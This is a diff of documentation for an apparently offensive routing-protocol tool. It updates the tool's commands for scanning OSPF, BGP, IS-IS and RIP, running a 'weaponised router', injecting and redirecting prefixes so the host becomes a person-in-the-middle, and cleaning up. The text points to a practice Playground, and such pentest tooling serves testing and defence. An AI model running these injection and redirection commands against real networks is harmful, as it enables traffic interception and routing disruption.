@@ -19,10 +19,10 @@ templates (in `/tmp/config`, or `--path`) for use in the attack phase. It does
 
 ```bash
 # scan every protocol on eth0
-sudo .venv/bin/python main.py --interface eth0 --scan
+sudo -E uv run routopsy --interface eth0 --scan
 
 # scan only OSPF and IS-IS
-sudo .venv/bin/python main.py --interface eth0 --protocol ospf isis --scan
+sudo -E uv run routopsy --interface eth0 --protocol ospf isis --scan
 ```
 
 `--count` sets how many packets to capture. For the multicast IGPs (OSPF/RIP/
@@ -32,7 +32,7 @@ so use `--scan-timeout` instead of a fixed count:
 
 ```bash
 # bounded 20s capture — the right way to scan quiet unicast BGP
-sudo .venv/bin/python main.py --interface eth0 --protocol bgp --scan --scan-timeout 20
+sudo -E uv run routopsy --interface eth0 --protocol bgp --scan --scan-timeout 20
 ```
 
 Example detections:
@@ -59,7 +59,7 @@ Docker **host network**, so routes it learns are installed into the host's own
 routing table.
 
 ```bash
-sudo .venv/bin/python main.py --interface eth0 --protocol ospf --attack --target 10.10.10.1
+sudo -E uv run routopsy --interface eth0 --protocol ospf --attack --target 10.10.10.1
 ```
 
 Inspect the weaponised router at any time:
@@ -81,11 +81,11 @@ gateway — a person-in-the-middle for that prefix.
 
 ```bash
 # OSPF
-sudo .venv/bin/python main.py --interface eth0 --protocol ospf --inject 10.99.0.0/16 --target 10.10.10.1
+sudo -E uv run routopsy --interface eth0 --protocol ospf --inject 10.99.0.0/16 --target 10.10.10.1
 # BGP (pair with --scan-timeout so detection fires)
-sudo .venv/bin/python main.py --interface eth0 --protocol bgp --inject 203.0.113.0/24 --target 10.20.20.1 --scan-timeout 20
+sudo -E uv run routopsy --interface eth0 --protocol bgp --inject 203.0.113.0/24 --target 10.20.20.1 --scan-timeout 20
 # IS-IS
-sudo .venv/bin/python main.py --interface eth0 --protocol isis --inject 10.88.88.0/24 --target 10.60.60.1
+sudo -E uv run routopsy --interface eth0 --protocol isis --inject 10.88.88.0/24 --target 10.60.60.1
 ```
 
 Confirm on the victim that the prefix was installed via the attacker, e.g.:
@@ -117,7 +117,7 @@ terminates on your host instead of being forwarded to the real gateway — usefu
 for honeypots or for forwarding elsewhere with `socat`.
 
 ```bash
-sudo .venv/bin/python main.py --interface eth0 --protocol ospf --redirect 1.3.3.0/24 --target 10.10.10.1
+sudo -E uv run routopsy --interface eth0 --protocol ospf --redirect 1.3.3.0/24 --target 10.10.10.1
 ```
 
 ## Local
@@ -162,7 +162,7 @@ sends to `H` now flows **through** the attacker, while `H` itself keeps working.
 
 ```bash
 # Intercept ingress traffic to a local host H (10.80.80.50), via victim router R
-sudo .venv/bin/python main.py --interface eth0 --protocol ospf \
+sudo -E uv run routopsy --interface eth0 --protocol ospf \
      --inject-local 10.80.80.50/32 --target 10.80.80.1
 ```
 
@@ -178,7 +178,7 @@ forwarded on to the real `H`, it **terminates on the attacker** (honeypot, or
 forward elsewhere with `socat`).
 
 ```bash
-sudo .venv/bin/python main.py --interface eth0 --protocol ospf \
+sudo -E uv run routopsy --interface eth0 --protocol ospf \
      --redirect-local 10.80.80.50/32 --target 10.80.80.1
 ```
 
@@ -193,5 +193,5 @@ sudo .venv/bin/python main.py --interface eth0 --protocol ospf \
 Practise all of this safely in the [Playground](Playground). When finished:
 
 ```bash
-sudo .venv/bin/python main.py --interface eth0 --clean
+sudo -E uv run routopsy --interface eth0 --clean
 ```
